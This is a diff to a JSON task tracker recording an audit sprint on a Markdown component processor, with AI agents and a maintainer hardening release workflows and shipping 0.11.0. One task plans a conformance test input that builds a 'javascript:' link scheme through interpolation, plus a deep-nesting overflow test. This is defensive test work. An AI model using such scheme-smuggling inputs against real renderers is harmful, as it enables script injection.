+      "review_requested_at": "2026-11-24T19:11:55Z",
+      "notes": [
+        {
+          "at": "2026-11-24T19:11:55Z",
+          "kind": "review",
+          "text": "CR-119: Expansion counts work, not only nodes made",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T19:30:21Z",
+          "kind": "note",
+          "text": "Approved: in CR-119 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T19:30:32Z",
+          "kind": "outcome",
+          "text": "Approved in CR-119: a work limit of 1,000,000 iterations and invocations, examples sharing their document limits, and a limits key for conformance cases.",
+          "by": "claude:e419ca2a"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T19:11:55Z",
+          "to": "2026-11-24T19:30:21Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T19:30:32Z",
+      "completed_by": "claude:e419ca2a"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8ce46117dbf8",
+      "name": "Processor: what the spec decisions settled",
+      "type": "feature",
+      "priority": "P1",
+      "labels": [
+        "audit",
+        "security",
+        "processor",
+        "spec"
+      ],
+      "description": "Build what the spec decisions task (CMD-270) put into the spec ([the audit](docs/codebase-audit.md) S4 processor side, S9, S28 W109, S31).\n\n- **A release's own name (§6.4):** a release whose `package.json` `name` isn't the imported pack, or whose `version` is outside the import's version, is F026 with the reason, where `crates/processor/src/resolve/load/packs.rs` checks `export.pack` today.\n- **A nesting depth (§8.5, F038, new):** blocks nested deeper than 100 (containers, quotes, list items) are F038 at parsing, in `Converter::blocks` (`parse/blocks.rs`), the block that crossed it rendered as plain text; invocations nested deeper than 100 are F038 at evaluating, with a depth carried in `Expander::expanding`, the invocation rendering its fallback. Add `Code::F038`, its stages, move its row in the Developer's Guide's chapter 22 from \"In the catalogue, not reported\" to the `parse` and `evaluate` tables, and check that 10,000 nested `> ` markers on one line don't overflow before the converter sees them (the `markdown-rs` fork).\n- **W109 (§8.1):** warn whenever an interpolation comes before a URL's first `:`, `/`, `?` or `#` as written and the result isn't relative or `https:`, `http:` or `mailto:` (`expand/text.rs` `checked_url`). A written scheme before the interpolation (`app:notes/{{id}}`) is checked as a written URL.\n- **Classes and ids (§15):** stay as written; nothing to change in the processor. The renderer's docs for hosts (`npm-packages/render`) say to render into an area the host's own styles don't reach, as §15 now says.\n\n## Tests\nConformance cases for F026 (a release under another name), F038 (blocks and invocations) and W109 (`[x](java{{md.input.s}})`, and `app:notes/{{id}}` not warned); unit tests for 10,000 nested `> ` markers.\n",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [
+        "01a1f7b7-53d9-7730-bb1c-8cd8e8485171"
+      ],
+      "files": [
+        "crates/processor/src/resolve/load/packs.rs",
+        "crates/processor/src/parse/blocks.rs",
+        "crates/processor/src/expand.rs",
+        "crates/processor/src/expand/text.rs",
+        "conformance/"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-24T20:08:28Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:e419ca2a",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "number": 282,
+      "started_at": "2026-11-24T18:59:28Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "14bc4274825cffdf567b63683e8626a9e88b744f",
+      "code_reviews": [
+        {
+          "id": "01a20f10-e153-7300-a762-6b53eb6ae950",
+          "ref": "CR-120"
+        }
+      ],
+      "review_requested_at": "2026-11-24T19:38:14Z",
+      "notes": [
+        {
+          "at": "2026-11-24T19:38:14Z",
+          "kind": "review",
+          "text": "CR-120: What the spec decisions settled, in the processor",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T20:08:13Z",
+          "kind": "note",
+          "text": "Approved: in CR-120 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T20:08:28Z",
+          "kind": "outcome",
+          "text": "Approved in CR-120: release names (F026), nesting limit (F038) at parse and expansion, W109 for an interpolation in the scheme, and the renderer note for hosts.",
+          "by": "claude:e419ca2a"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T19:38:14Z",
+          "to": "2026-11-24T20:08:13Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T20:08:28Z",
+      "completed_by": "claude:e419ca2a"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cf7fbc6bc15",
+      "name": "Release: the crates script refuses what it doesn't understand",
+      "type": "infra",
+      "priority": "P1",
+      "labels": [
+        "audit",
+        "release"
+      ],
+      "description": "Audit S26 and the crates parts of B25 ([the audit](docs/codebase-audit.md)), in `.github/scripts/publish-crates.sh`, with the maintainer, since it publishes.\n\n- Any argument other than exactly `--dry-run` publishes for real; reject unknown arguments with a usage message.\n- Any crates.io API failure counts as \"not published\" (`curl -sf`); skip on 200, publish on 404, stop on anything else.\n- The dry run lists files and builds nothing; package the workspace crates without `--list`, and have the Tauri check package `tauri-plugin-compmd` where WebKitGTK is installed.\n\n## Tests\nRun the dry run in `cargo make linux` with a mistyped flag (refused) and the right one.",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [],
+      "files": [
+        ".github/scripts/publish-crates.sh",
+        ".github/workflows/tauri.yml",
+        "RELEASING.md"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-25T00:45:41Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "with": "user",
+      "number": 301,
+      "commit": "57b623b73fadf1d98faad35e11791d7128fac987",
+      "blocks": [
+        {
+          "from": "2026-11-25T00:30:17Z",
+          "to": "2026-11-25T00:33:00Z",
+          "on": "user"
+        }
+      ],
+      "attempts": [
+        {
+          "from": "2026-11-25T00:07:04Z",
+          "to": "2026-11-25T00:30:17Z",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "notes": [
+        {
+          "at": "2026-11-25T00:33:00Z",
+          "kind": "answer",
+          "text": "Committed in 1eb1a87 (arguments refused, the crates.io probe). Left: the dry run in `cargo make linux` with a mistyped flag and the right one, which needs Docker running. Start Docker, and I run it? → Docker is running.",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T00:44:40Z",
+          "kind": "review",
+          "text": "CR-129: The crates script refuses unknown arguments and an unclear crates.io answer",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T00:45:30Z",
+          "kind": "note",
+          "text": "Approved: in CR-129 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-25T00:45:41Z",
+          "kind": "outcome",
+          "text": "CR-129 approved: the crates script refuses unknown arguments and stops on any crates.io answer but 200 or 404; checked on macOS and in `cargo make linux`. The building dry run is CMD-406.",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "started_at": "2026-11-25T00:33:06Z",
+      "started_by": "claude:89a77ee9",
+      "code_reviews": [
+        {
+          "id": "01a21029-6cfc-7468-b17b-80044479b327",
+          "ref": "CR-129"
+        }
+      ],
+      "review_requested_at": "2026-11-25T00:44:40Z",
+      "reviews": [
+        {
+          "from": "2026-11-25T00:44:40Z",
+          "to": "2026-11-25T00:45:30Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-25T00:45:41Z",
+      "completed_by": "claude:89a77ee9"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cf8bc51ced8",
+      "name": "Release: npm is staged by a job that only stages",
+      "type": "infra",
+      "priority": "P1",
+      "labels": [
+        "audit",
+        "security",
+        "release"
+      ],
+      "description": "Audit S25, the npm part of B25, R12 and I7 ([the audit](docs/codebase-audit.md)). A change to the release workflows, made with the maintainer.\n\n- The release job holds `id-token: write` while it installs and runs every dependency's build scripts and tests (`.github/workflows/release.yml`); split it into a build-check-pack job without the token that uploads the tarballs, and a small job with it that only downloads them and stages; no caches on the staging path. The same for the two pack release workflows.\n- \"Already on npm\" is decided by `npm view`'s exit status; compare its output with the version.\n- The package list of a release is written six times; derive it once.\n- `release-mermaid.yml` and `release-wireframe.yml` are the same 50 lines; one reusable workflow with a pack input, using `./.github/actions/webkit`.\n\n## Done when\nA release's dry run on a test tag (or `workflow_dispatch`) stages nothing it shouldn't, and RELEASING.md says how the jobs are split.",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [],
+      "files": [
+        ".github/workflows/release.yml",
+        ".github/workflows/release-mermaid.yml",
+        ".github/workflows/release-wireframe.yml",
+        "RELEASING.md"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-25T00:56:27Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "with": "user",
+      "number": 302,
+      "commit": "63aea362d8906dbc2bd3e753207de22936d671b6",
+      "blocks": [
+        {
+          "from": "2026-11-25T00:30:17Z",
+          "to": "2026-11-25T00:46:34Z",
+          "on": "user"
+        }
+      ],
+      "attempts": [
+        {
+          "from": "2026-11-25T00:11:53Z",
+          "to": "2026-11-25T00:30:17Z",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "notes": [
+        {
+          "at": "2026-11-25T00:46:34Z",
+          "kind": "answer",
+          "text": "Committed in 63aea36 (build and stage jobs, one package list, the npm view check, a dispatch dry run). Left: the dry run on GitHub, `gh workflow run release.yml --ref main`, which needs these commits pushed. Push, then run it? → Pushed in 12d9618; the dry run goes on main now.",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T00:56:13Z",
+          "kind": "review",
+          "text": "CR-131: npm staged by a job that only stages",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T00:56:17Z",
+          "kind": "note",
+          "text": "Approved: in CR-131 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-25T00:56:27Z",
+          "kind": "outcome",
+          "text": "CR-131 approved: npm is staged by a `stage` job that only stages; `build` holds no token. The full dry run through `stage` is CMD-407 step 4.",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "started_at": "2026-11-25T00:46:39Z",
+      "started_by": "claude:89a77ee9",
+      "code_reviews": [
+        {
+          "id": "01a21034-024f-773c-ac88-6978609785ba",
+          "ref": "CR-131"
+        }
+      ],
+      "review_requested_at": "2026-11-25T00:56:13Z",
+      "reviews": [
+        {
+          "from": "2026-11-25T00:56:13Z",
+          "to": "2026-11-25T00:56:17Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-25T00:56:27Z",
+      "completed_by": "claude:89a77ee9"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cf9b9e75a80",
+      "name": "CI: the site checked before merge, and deployed for what it ships",
+      "type": "infra",
+      "priority": "P2",
+      "labels": [
+        "audit",
+        "website",
+        "release"
+      ],
+      "description": "Audit B21, B22, B23 and I8 ([the audit](docs/codebase-audit.md)). Workflow changes, made with the maintainer.\n\n- The Pages path filter omits `npm-packages/sandbox`, `devtools`, `vite`, `registry`, `crates/pack-types`, `spec/compmd-registry-v1.md` and `conformance/`; the Tauri filter omits `wasm`, `host-js`, `pack`, the fork, `Cargo.lock` and the toolchain.\n- The site check never runs before a merge; add `pull_request` to `pages.yml` with deploy only off pull requests.\n- The first released spec tag will probably meet the `github-pages` environment's branch rule, and a tag run builds the whole site from the tag's commit; decide the rule and whether a tag run builds from `main`.\n- Three documents say the site deploys on a release tag; it deploys on `spec-v*` only, so the install line can name a version before it is installable. Decide which is meant and make the docs say it.\n\n## Done when\nA pull request touching the sandbox runs the site check; docs/releases.md, website/docs/design.md and the workflow agree.",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [],
+      "files": [
+        ".github/workflows/pages.yml",
+        ".github/workflows/tauri.yml",
+        "docs/releases.md",
+        "website/docs/design.md"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-25T00:54:53Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "with": "user",
+      "number": 303,
+      "commit": "7985a421e919ac4dab514f10649932151d311b67",
+      "blocks": [
+        {
+          "from": "2026-11-25T00:30:17Z",
+          "to": "2026-11-25T00:46:35Z",
+          "on": "user"
+        }
+      ],
+      "attempts": [
+        {
+          "from": "2026-11-25T00:19:25Z",
+          "to": "2026-11-25T00:30:17Z",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "notes": [
+        {
+          "at": "2026-11-25T00:46:35Z",
+          "kind": "answer",
+          "text": "Committed in 7985a42 (the filters, Pages on pull requests without deploying, no tag trigger, the documents). Left: a pull request touching the sandbox runs the site check, which needs these commits pushed and a test pull request. Push, then open one? → Pushed in 12d9618; a test pull request touching the sandbox goes next.",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T00:54:35Z",
+          "kind": "review",
+          "text": "CR-130: The site checked on pull requests, and deployed from main only",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T00:54:43Z",
+          "kind": "note",
+          "text": "Approved: in CR-130 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-25T00:54:53Z",
+          "kind": "outcome",
+          "text": "CR-130 approved: Pages checks pull requests without deploying and deploys from `main` only; test PR #7 showed it.",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "started_at": "2026-11-25T00:46:39Z",
+      "started_by": "claude:89a77ee9",
+      "code_reviews": [
+        {
+          "id": "01a21032-8333-73d4-ba03-0fef4f854148",
+          "ref": "CR-130"
+        }
+      ],
+      "review_requested_at": "2026-11-25T00:54:35Z",
+      "reviews": [
+        {
+          "from": "2026-11-25T00:54:35Z",
+          "to": "2026-11-25T00:54:43Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-25T00:54:53Z",
+      "completed_by": "claude:89a77ee9"
+    },
+    {
+      "id": "01a20b2b-acf7-7488-9633-037c2bb9a21a",
+      "name": "The wireframe pack's trusted publisher moved to release-packs.yml",
+      "type": "infra",
+      "priority": "P3",
+      "labels": [
+        "packs",
+        "release"
+      ],
+      "description": "`@comp-markdown/wireframe`'s npm trusted publisher is still `release-wireframe.yml`'s, a workflow that is gone, so `release-packs.yml` can't stage its next version (`ENEEDAUTH`, as Mermaid's 0.1.3 did on 2026-11-23, until its publisher was moved).\n\n## How\nThe maintainer moves it as [RELEASING.md](RELEASING.md#:~:text=The%20Mermaid%20and%20wireframe%20packs) says (list its publisher's id, revoke it, set one for `release-packs.yml`), with their npm one-time code, **right before the wireframe pack's next release**: a new trusted publisher that hasn't published within 2 days expires. Then that release goes through `cargo make release-packs` as the others do.",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [],
+      "files": [],
+      "created_at": "2026-11-24T01:29:01Z",
+      "updated_at": "2026-11-24T23:43:13Z",
+      "created_by": "claude:a7b49598",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-24T01:29:01Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "with": "user",
+      "number": 396,
+      "started_at": "2026-11-24T22:46:25Z",
+      "started_by": "claude:89a77ee9",
+      "commit": "b26824bfdf8a5bd7299bbdcd31c01eb0d6395df5",
+      "code_reviews": [
+        {
+          "id": "01a20ff0-d4e1-7046-9118-29d1c49a1555",
+          "ref": "CR-127"
+        }
+      ],
+      "review_requested_at": "2026-11-24T23:42:51Z",
+      "notes": [
+        {
+          "at": "2026-11-24T23:42:51Z",
+          "kind": "review",
+          "text": "CR-127: The wireframe pack released by release-packs.yml, as 0.1.1",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-24T23:43:02Z",
+          "kind": "note",
+          "text": "Approved: in CR-127 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T23:43:13Z",
+          "kind": "outcome",
+          "text": "CR-127 approved: wireframe 0.1.1 staged by `release-packs.yml` and `latest` on npm.",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T23:42:51Z",
+          "to": "2026-11-24T23:43:02Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T23:43:13Z",
+      "completed_by": "claude:89a77ee9"
+    },
+    {
+      "id": "01a20ec9-4d68-75f4-a51d-6e97ed68a787",
+      "name": "Sandbox: the not-drawn-yet test waits for each use",
+      "type": "bugfix",
+      "priority": "P1",
+      "description": "`test/not-drawn-yet.test.ts` (host mode) waited for the inline use's fallback to go, then expected the block use's fallback gone too. Each use shows its fallback until its own frame has drawn (spec §7.4), so the inline one can draw first: the test failed whenever it did (\"The cheese was  at best.A block's fallback\").\n\n## Change\nPoll until neither fallback is shown.\n\n## Tests\nThe test passes, alone and in the package's run.\n",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [],
+      "files": [],
+      "created_at": "2026-11-24T18:20:03Z",
+      "updated_at": "2026-11-24T18:44:37Z",
+      "created_by": "claude:e419ca2a",
+      "updated_by": "claude:e419ca2a",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-24T18:20:03Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "related": [
+        "01a20b2b-acf7-7488-9633-037b69233891"
+      ],
+      "number": 401,
+      "started_at": "2026-11-24T18:20:07Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "7f8a448313d0a91cde4c4b9c316b754561ca0939",
+      "code_reviews": [
+        {
+          "id": "01a20ed5-cf82-7724-991b-61a41bde0438",
+          "ref": "CR-117"
+        }
+      ],
+      "review_requested_at": "2026-11-24T18:33:43Z",
+      "notes": [
+        {
+          "at": "2026-11-24T18:33:43Z",
+          "kind": "review",
+          "text": "CR-117: The not-drawn-yet test waits for each use",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T18:44:28Z",
+          "kind": "note",
+          "text": "Approved: in CR-117 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T18:44:37Z",
+          "kind": "outcome",
+          "text": "Approved in CR-117: the test polls until neither fallback is shown.",
+          "by": "claude:e419ca2a"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T18:33:43Z",
+          "to": "2026-11-24T18:44:28Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T18:44:37Z",
+      "completed_by": "claude:e419ca2a"
+    },
+    {
+      "id": "01a20fe9-a0ca-74b1-bc19-28163216a256",
+      "name": "Components the host implements: listed by the processor, mounted from `trusted`",
+      "type": "bugfix",
+      "priority": "P1",
+      "labels": [
+        "sandbox",
+        "processor"
+      ],
+      "description": "Spec §7.1: in an ambient pack, a signature fence with no component of its name declares one whose code the processor provides. A host using one, with the pack trusted in its policy and the component's mount in `createSandbox({ page: \"host\", trusted })`, gets its fallback: `host_components()` leaves the component out (`crates/processor/src/resolve.rs`, `host_code` returns `None` for `Body::Processor`), so the sandbox never learns it is the host's. [Decision 11 of the sandbox's design](docs/running-components-in-the-sandbox.md#:~:text=A%20component%20the%20host%20implements%20runs%20only%20in%20the%20host%27s%20page) settles how it works.\n\n## Decided\n- **The processor lists it** among the host components the document reaches: its name, its pack, its pack's trust from the policy, its `print`; no language and no code, marked as provided by the host. `@compmd/core`'s processor-implemented components stay out.\n- **Only at the trusted level.** In host mode, a trusted one mounts the `trusted` mount of its name. One of an ambient pack the policy makes strict or permissive shows its fallback with `not-here`: the host's code never goes into a frame.\n- **No mount, the fallback**, reported as `missing`, naming the component.\n\n## Change\n- **Spec §7.1** (and §15 if needed): a component the host implements runs only at the trusted level, in the host's page; at another level its uses show their fallbacks. Its entry under `### Unreleased` in `spec/CHANGELOG.md`, and a conformance case if the expanded tree changes.\n- **Processor:** `HostComponent` can describe a host-provided component (`language` and `code` optional or a variant of their own, and the marker), serialized as `@compmd/sandbox` reads it; `host_components` includes ambient packs' signature-only components. The processor's README says so, under 0.11.0.\n- **WebAssembly package and `@compmd/sandbox`:** the JSON type and `ComponentCode` accept the entry; `Mounts` mounts the trusted mount, or reports `not-here` or `missing` as decided. Check what is reported today for a trusted component with no mount.\n- The sandbox README's `trusted` option says what it mounts.\n- The design edit (decision 11) is uncommitted in the working tree and goes in with this task's commit.\n\n## Tests\n- Processor: a trusted ambient pack's signature-only component the document uses is in `host_components()` with its trust and pack, and no code; one the document doesn't use isn't; core's components aren't.\n- Sandbox, in Chrome and WebKit: a trusted ambient pack's signature-only component mounts through `trusted`; the same pack as strict runs no host code and shows the fallback with `not-here`; a trusted one with no mount shows the fallback, reported as `missing`.",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [],
+      "files": [
+        "spec/compmd-spec-v1.md",
+        "spec/CHANGELOG.md",
+        "crates/processor/src/resolve.rs",
+        "crates/processor/README.md",
+        "npm-packages/sandbox/src/mounts.ts",
+        "npm-packages/sandbox/README.md",
+        "docs/running-components-in-the-sandbox.md"
+      ],
+      "created_at": "2026-11-24T23:34:59Z",
+      "updated_at": "2026-11-25T00:07:34Z",
+      "created_by": "claude:89a77ee9",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-24T23:34:59Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "number": 405,
+      "started_at": "2026-11-24T23:35:52Z",
+      "started_by": "claude:89a77ee9",
+      "notes": [
+        {
+          "at": "2026-11-24T23:46:26Z",
+          "kind": "note",
+          "text": "For the 0.11.0 notes: breaking for Rust code, `HostComponent::language` is now `Option<Language>` (`None` for a component the host implements); in TypeScript, `HostComponent.language` is optional.",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-24T23:59:05Z",
+          "kind": "review",
+          "text": "CR-128: Components the host implements reach it, at the trusted level only",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T00:07:17Z",
+          "kind": "note",
+          "text": "Approved: in CR-128 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-25T00:07:34Z",
+          "kind": "outcome",
+          "text": "CR-128 approved: components the host implements are listed by the processor and mounted from `trusted`, at the trusted level only.",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "commit": "d8911f1e14f4c9aca2404a466bda49e34023f11c",
+      "code_reviews": [
+        {
+          "id": "01a20fff-b113-7790-bca2-e41fad5d0c81",
+          "ref": "CR-128"
+        }
+      ],
+      "review_requested_at": "2026-11-24T23:59:05Z",
+      "reviews": [
+        {
+          "from": "2026-11-24T23:59:05Z",
+          "to": "2026-11-25T00:07:17Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-25T00:07:34Z",
+      "completed_by": "claude:89a77ee9"
+    },
+    {
+      "id": "01a21022-abb8-7674-bdd0-7ad84e852470",
+      "name": "Release 0.11.0",
+      "type": "infra",
+      "priority": "P1",
+      "labels": [
+        "release"
+      ],
+      "description": "Release the implementation as 0.11.0, with the maintainer, as [releases](docs/releases.md#a-release-step-by-step) and [RELEASING.md](RELEASING.md) say: the audit sprint's fixes, the public expression API (CMD-399), and components the host implements (CMD-405).\n\n## Steps\n1. **The spec's revision:** cut the next draft for what is under `### Unreleased` (`cargo make spec-revision`), and set `compmd::SPEC_VERSION` to it.\n2. **What 0.11.0 changes**, in each package's README and the processor crate's, as CMD-390 did for 0.10.0. Breaking for Rust code: `HostComponent::language` is `Option<Language>` (CMD-405's note); in TypeScript, `HostComponent.language` is optional. Read the sprint's other tasks for breaking changes to list.\n3. **The version** 0.11.0 in every package's `package.json`, in the crates' `Cargo.toml`s (`compmd`, `compmd-pack`, `compmd-host`, `tauri-plugin-compmd`) and in the Tauri lockfiles, in one commit; `cargo make ci` and the Tauri check green.\n4. **The release's dry run** on `main` (`gh workflow run release.yml --ref main`, CMD-302): green, nothing staged.\n5. **The tag** `v0.11.0`, pushed with the maintainer's go; the maintainer approves the staged npm packages (`cargo make approve-release`) and the `crates` job's deployment on GitHub.\n6. **Check:** each package's `latest` on npm and `cargo search compmd` give 0.11.0.\n\n## Done when\n0.11.0 is on npm and crates.io, and the READMEs say what it changes.",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [
+        "01a1f7b7-53d9-7730-bb1c-8cf7fbc6bc15",
+        "01a1f7b7-53d9-7730-bb1c-8cf8bc51ced8",
+        "01a1f7b7-53d9-7730-bb1c-8cf9b9e75a80"
+      ],
+      "files": [
+        "crates/processor/src/lib.rs",
+        "crates/processor/README.md",
+        "crates/processor/Cargo.toml",
+        "crates/tauri/Cargo.toml",
+        "npm-packages/render/README.md",
+        "npm-packages/wasm/README.md",
+        "npm-packages/sandbox/README.md"
+      ],
+      "created_at": "2026-11-25T00:37:17Z",
+      "updated_at": "2026-11-25T02:27:21Z",
+      "created_by": "claude:89a77ee9",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-25T00:37:17Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "with": "user",
+      "number": 407,
+      "notes": [
+        {
+          "at": "2026-11-25T00:56:18Z",
+          "kind": "note",
+          "text": "Step 4 is the first full run of CMD-302’s split: packing, the artifact, the `stage` job and `npm publish --dry-run`. Run 45520734362 stopped earlier, at the `SPEC_VERSION` check, as it should before step 1. Look at the `stage` job’s log, not only its result.",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T02:10:57Z",
+          "kind": "review",
+          "text": "CR-132: Release 0.11.0",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T02:27:11Z",
+          "kind": "note",
+          "text": "Approved: in CR-132 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-25T02:27:21Z",
+          "kind": "outcome",
+          "text": "CR-132 approved: 0.11.0 is `latest` for all 11 `@compmd` packages on npm, and on crates.io for `compmd`, `compmd-pack`, `compmd-host` and `tauri-plugin-compmd`.",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "started_at": "2026-11-25T00:56:36Z",
+      "started_by": "claude:89a77ee9",
+      "commit": "2ca66f4d849b27f892ad16ba70fb83ac31dc978b",
+      "code_reviews": [
+        {
+          "id": "01a21078-6d2f-76fc-a157-31e790f834cf",
+          "ref": "CR-132"
+        }
+      ],
+      "review_requested_at": "2026-11-25T02:10:57Z",
+      "reviews": [
+        {
+          "from": "2026-11-25T02:10:57Z",
+          "to": "2026-11-25T02:27:11Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-25T02:27:21Z",
+      "completed_by": "claude:89a77ee9"
     }
   ]
 }
